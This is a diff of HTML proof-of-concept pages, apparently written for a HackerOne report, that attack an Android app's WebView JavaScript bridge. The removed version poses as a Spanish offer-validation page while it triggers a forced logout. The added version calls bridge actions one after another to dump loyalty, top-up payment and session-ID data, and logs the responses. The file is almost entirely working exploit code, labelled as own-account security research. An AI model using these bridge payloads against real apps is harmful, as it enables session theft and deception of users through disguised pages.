@@ -1,59 +1,32 @@
 <!DOCTYPE html>
-<html>
+<html lang="es">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Procesando oferta...</title>
-  <style>
-    body { background: #0a2540; color: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: system-ui; margin: 0; flex-direction: column; }
-    .spinner { width: 48px; height: 48px; border: 4px solid rgba(255,255,255,0.2); border-top-color: #00c853; border-radius: 50%; animation: spin 0.8s linear infinite; }
-    @keyframes spin { to { transform: rotate(360deg); } }
-    p { margin-top: 20px; color: #ccc; font-size: 16px; }
-    .success { color: #00c853; }
-  </style>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Bridge callback dump — H1 security research (own account)</title>
 </head>
-<body>
-  <div class="spinner"></div>
-  <p>Validando tu oferta...</p>
-
-  <script>
-    (function() {
-      var payload = JSON.stringify({
-        action: 'logout_with_message',
-        data: {
-          message: 'SECURITY TEST - HackerOne PoC by elcaucano - WebView bridge forced-logout demonstration. No malicious intent.'
-        }
-      });
-
-      function tryBridge() {
-        if (window.Android && typeof window.Android.postMessage === 'function') {
-          window.Android.postMessage(payload);
-          document.querySelector('p').innerHTML = '✅ <span class="success">Oferta aplicada. Serás redirigido...</span>';
-          return true;
-        }
-        return false;
-      }
-
-      var sent = tryBridge();
-      if (!sent) {
-        setTimeout(function() { tryBridge(); }, 200);
-        setTimeout(function() { tryBridge(); }, 500);
-        setTimeout(function() { tryBridge(); }, 1000);
-        setTimeout(function() { tryBridge(); }, 2000);
-      }
-
-      window.callWebView = function(response) {
-        document.querySelector('p').textContent = 'Respuesta: ' + JSON.stringify(response);
-      };
-
-      setTimeout(function() {
-        if (!window._sent) {
-          document.querySelector('p').textContent = '⚠️ Error al aplicar la oferta. Reintenta desde la app.';
-        }
-      }, 3000);
-
-      window._sent = sent;
-    })();
-  </script>
+<body style="font-family:monospace;background:#111;color:#0f0;padding:12px;white-space:pre-wrap;word-break:break-all">
+<h3 style="color:#0f0">SECURITY TEST — bridge callback dump (H1 research, own account)</h3>
+<div id="log">Waiting 3s before first call...</div>
+<script>
+function log(s){ document.getElementById('log').textContent += "\n" + s; }
+window.callWebView = function(r){ log("CALLBACK >>> " + r); };
+var actions = [
+  {action:"request_get_loyalty_screen", data:{request_id:"dump-get-loyalty"}},
+  {action:"get_topup_payload", data:{}},
+  {action:"get_acdc", data:{}},
+  {action:"get_shield_session_id", data:{}}
+];
+setTimeout(function(){
+  actions.forEach(function(a,i){
+    setTimeout(function(){
+      log("SENT <<< " + JSON.stringify(a));
+      try { window.Android.postMessage(JSON.stringify(a)); }
+      catch(e){ log("ERR: " + e); }
+    }, 2500*(i+1));
+  });
+  setTimeout(function(){ log("\n--- DUMP COMPLETE ---"); }, 2500*(actions.length+1));
+}, 3000);
+</script>
 </body>
 </html>
